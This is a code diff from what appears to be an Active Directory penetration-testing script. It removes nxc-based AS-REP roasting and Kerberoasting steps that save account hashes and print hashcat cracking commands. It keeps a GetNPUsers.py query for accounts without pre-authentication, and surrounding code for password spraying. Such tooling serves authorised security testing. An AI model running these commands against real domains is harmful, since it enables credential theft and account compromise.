@@ -1372,19 +1372,6 @@ def user_spraying(r, d, u=None, p=None, k=False, cred_status=None):
     # Run AS-REP roast check with GetNPUsers.py (preserve existing behavior)
     cmd_str = f"GetNPUsers.py {d}/ -no-pass -usersfile {USERS_FILE} -dc-ip {r} | grep -v 'KDC_ERR_C_PRINCIPAL_UNKNOWN'"
     run_command(cmd_str, "Find users with Kerberos pre-auth disabled", is_shell_command=True)
-
-    # Also try nxc AS-REP roasting.. saves hashes to file
-    asrep_file = "asrep_hashes.txt"
-    if os.path.exists(USERS_FILE):
-        _, asrep_rc = run_command(
-            ["nxc", "ldap", r, "-u", USERS_FILE, "-p", "", "--asreproast", asrep_file],
-            "AS-REP Roasting via nxc (hash capture)", capture_output=True
-        )
-        if asrep_rc == 0 and os.path.exists(asrep_file) and os.path.getsize(asrep_file) > 0:
-            print_status(f"[+] AS-REP hashes saved to {asrep_file}")
-            print_status(colored(f"    Crack with: hashcat -m 18200 {asrep_file} <wordlist>", "yellow"))
-        else:
-            print_status("[*] No AS-REP roastable accounts found via nxc.")
     
     # Get password policy before spraying to check lockout thresholds
     policy = get_password_policy(r, u, p, k)
@@ -1439,18 +1426,6 @@ def kerberoasting(r, f, d, u, p, k):
 
     # Run the command and capture ALL output (stdout + stderr)
     output, _ = run_command(base_cmd, "Request TGS for service accounts", capture_output=True)
-
-    # Run nxc kerberoasting to capture hashes to file
-    kerberoast_file = "kerberoast_hashes.txt"
-    _, kerb_rc = run_command(
-        ["nxc", "ldap", r, "-u", u, "-p", p] + kerberos_auth + ["--kerberoasting", kerberoast_file],
-        "Kerberoasting via nxc (hash capture)", capture_output=True
-    )
-    if kerb_rc == 0 and os.path.exists(kerberoast_file) and os.path.getsize(kerberoast_file) > 0:
-        print_status(f"[+] Kerberoast hashes saved to {kerberoast_file}")
-        print_status(colored(f"    Crack with: hashcat -m 13100 {kerberoast_file} <wordlist>", "yellow"))
-    else:
-        print_status("[*] No kerberoastable SPNs found via nxc.")
     
     NTLM_FAILED = "NTLM negotiation failed"
     INVALID_CREDENTIALS = "invalidCredentials"
